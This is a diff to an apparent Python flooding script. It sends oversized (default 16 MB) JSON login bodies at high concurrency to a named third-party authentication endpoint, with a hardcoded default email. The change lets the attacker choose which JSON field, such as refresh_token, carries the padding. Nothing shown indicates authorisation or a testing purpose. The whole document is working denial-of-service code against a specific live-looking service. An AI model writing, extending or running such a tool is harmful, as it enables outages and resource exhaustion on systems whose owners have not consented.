@@ -30,8 +30,8 @@ UA = [
 ]
 
 
-def build_payload(email: str, size_mb: float) -> bytes:
-    head = ('{"email":"%s","password":"x","pad":"' % email).encode()
+def build_payload(field: str, size_mb: float) -> bytes:
+    head = ('{"%s":"' % field).encode()
     tail = b'"}'
     body_len = max(1024, int(size_mb * 1024 * 1024) - len(head) - len(tail))
     return head + b"A" * body_len + tail
@@ -74,13 +74,14 @@ async def main():
     ap = argparse.ArgumentParser()
     ap.add_argument("--url", default="https://api.xjzznb.xyz/api/v1/auth/login")
     ap.add_argument("--email", default="3694512240@qq.com")
+    ap.add_argument("--field", default="pad", help="JSON string field carrying the big pad (e.g. refresh_token)")
     ap.add_argument("--size-mb", type=float, default=16)
     ap.add_argument("--concurrency", type=int, default=64)
     ap.add_argument("--duration", type=int, default=60)
     ap.add_argument("--timeout", type=float, default=120)
     args = ap.parse_args()
 
-    payload = build_payload(args.email, args.size_mb)
+    payload = build_payload(args.field, args.size_mb)
     print(f"payload={len(payload)/1048576:.1f}MB concurrency={args.concurrency} duration={args.duration}s")
     stats = Stats()
     args.end_ts = time.time() + args.duration
